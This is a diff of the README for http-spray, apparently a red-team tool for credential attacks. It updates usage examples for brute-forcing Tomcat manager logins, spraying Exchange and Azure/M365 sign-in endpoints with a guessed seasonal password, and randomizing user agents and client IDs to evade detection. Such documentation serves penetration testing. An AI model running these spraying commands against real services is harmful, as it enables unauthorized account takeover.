@@ -14,8 +14,8 @@ pipx install git+https://github.com/dadevel/http-spray.git
 Basic example: Brute force Tomcat manager login.
 
 ~~~ bash
-curl -LO https://github.com/dadevel/wordlists/raw/main/passwords/tomcat-credentials.txt
-http-spray -t https://app.corp.com/tomcat/manager/html -m basic -c ./tomcat-credentials.txt | tee -a ./http-spray.json | jq -c 'select(.status_code != 401)'
+curl -LO https://github.com/danielmiessler/SecLists/raw/refs/heads/master/Passwords/Default-Credentials/tomcat-betterdefaultpasslist.txt
+http-spray -t https://app.corp.com/tomcat/manager/html -m basic -c ./tomcat-betterdefaultpasslist.txt | tee -a ./http-spray.json | jq -c 'select(.status_code != 401)'
 ~~~
 
 ### Exchange
@@ -38,7 +38,7 @@ http-spray -t https://mail.corp.com/rpc/ -m ntlm ./users.txt -p 'Summer2023#' | 
 
 > [!note]
 > The endpoint `/autodiscover/autodiscover.xml` returns status 200 for successful logins, but `/rpc/` returns 404 in this case.
-> For additional endpoints see [here](https://github.com/dadevel/wordlists/raw/refs/heads/main/url-exchange.txt).
+> For additional endpoints see [src/http_spray/data/exchange.txt](./src/http_spray/data/exchange.txt).
 >
 > Furthermore Exchange accepts the following username formats: `jdoe`, `corp\jdoe`, `corp.com\jdoe` and `jdoe@corp.com` where `jdoe` is the *samaccountname*.
 > Depending on the environment the *mail* attribute, e.g. `john.doe@corp.com`, might work for the OWA web login.
@@ -72,11 +72,12 @@ http-spray -t https://login.windows.net/corp.com/oauth2/token -m msauth --client
 Password spraying against Azure/M365 with full request randomization.
 
 ~~~ bash
-http-spray -t https://login.microsoftonline.com/corp.com/oauth2/token -m msauth --user-agent ./wordlists/desktop-user-agents.csv --client-id ./wordlists/m365-public-clients.csv --resource ./wordlists/m365-resources.csv -u ./users.txt -p ./passwords.txt | tee -a ./http-spray.json
+http-spray -t https://login.microsoftonline.com/corp.com/oauth2/token -m msauth --user-agent ./desktop-user-agents.csv --client-id ./m365-public-clients.csv --resource ./m365-resources.csv -u ./users.txt -p ./passwords.txt | tee -a ./http-spray.json
 ~~~
 
 > [!note]
-> The username must be specified as email address, e.g. `john.doe@corp.com`.
+> The username must be specified as email address, e.g. `john.doe@corp.com`.  
+> The wordlists above are part of the Python package and can be found in [src/http_spray/data](./src/http_spray/data/).
 
 ### Push Notifications
 
